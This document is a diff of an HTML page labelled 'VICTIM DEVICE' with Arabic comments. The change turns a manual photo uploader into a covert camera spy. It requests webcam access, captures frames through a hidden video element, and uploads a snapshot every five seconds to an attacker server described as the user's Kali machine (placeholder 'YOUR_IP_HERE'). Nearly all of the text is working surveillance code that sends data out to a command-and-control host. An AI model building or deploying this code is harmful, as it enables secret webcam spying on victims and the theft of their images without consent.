@@ -1,55 +1,58 @@
 <!DOCTYPE html>
 <html>
 <body style="background:#000; color:#0f0; font-family:monospace; text-align:center; padding:20px;">
-    <h1>VICTIM DEVICE</h1>
-    <p>Status: Connected to C2</p>
-    <input type="file" id="photo" accept="image/*">
-    <button onclick="sendPhoto()">Send Photo to Server</button>
-    <p id="status"></p>
+    <h1>VICTIM DEVICE (AUTO CAPTURE)</h1>
+    <p>Status: <span id="status" style="color:red;">Disconnected</span></p>
+    <div id="camera-container" style="width:300px; margin:0 auto;"></div>
+    
+    <!-- كاميرا مخفية لأخذ الصور -->
+    <video id="video" style="display:none;" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
         const SERVER_URL = "http://YOUR_IP_HERE:5000"; // غيّر هذا لـ IP الكالي الخاص بك
+        
+        // محاولة الوصول للكاميرا
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                document.getElementById('status').innerText = "Connected & Capturing";
+                document.getElementById('status').style.color = "#0f0";
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
 
-        function sendPhoto() {
-            const input = document.getElementById('photo');
-            if (!input.files[0]) {
-                alert("اختر صورة أولاً");
-                return;
-            }
+                // دالة إرسال الصورة
+                function sendSnapshot() {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0);
+                    
+                    canvas.toBlob((blob) => {
+                        const formData = new FormData();
+                        formData.append('file', blob, "auto_capture.jpg");
+                        
+                        fetch(SERVER_URL + '/upload', { 
+                            method: 'POST', 
+                            body: formData 
+                        })
+                        .then(res => res.json())
+                        .then(data => {
+                            console.log("Sent:", data.filename);
+                        })
+                        .catch(err => console.error("Error sending:", err));
+                    }, 'image/jpeg');
+                }
 
-            const formData = new FormData();
-            formData.append('file', input.files[0]);
-
-            fetch(SERVER_URL + '/upload', {
-                method: 'POST',
-                body: formData
-            })
-            .then(response => response.json())
-            .then(data => {
-                document.getElementById('status').innerText = "Sent: " + data.filename;
+                // إرسال صورة كل 5 ثواني تلقائياً
+                setInterval(sendSnapshot, 5000);
             })
             .catch(err => {
-                document.getElementById('status').innerText = "Error: " + err;
+                document.getElementById('status').innerText = "Camera Access Denied";
+                alert("يجب السماح بالوصول للكاميرا!");
             });
-        }
-
-        // محاكاة إرسال صورة تلقائياً كل 5 ثواني (للتجربة)
-        setInterval(() => {
-            // إنشاء صورة وهمية صغيرة
-            const canvas = document.createElement('canvas');
-            canvas.width = 100;
-            canvas.height = 100;
-            const ctx = canvas.getContext('2d');
-            ctx.fillStyle = '#0f0';
-            ctx.fillRect(0,0,100,100);
-            canvas.toBlob((blob) => {
-                const formData = new FormData();
-                formData.append('file', blob, "auto_image.jpg");
-                
-                fetch(SERVER_URL + '/upload', { method: 'POST', body: formData })
-                .then(() => console.log("Auto sent"));
-            });
-        }, 5000);
     </script>
 </body>
-</html>
+                                                                     </html>
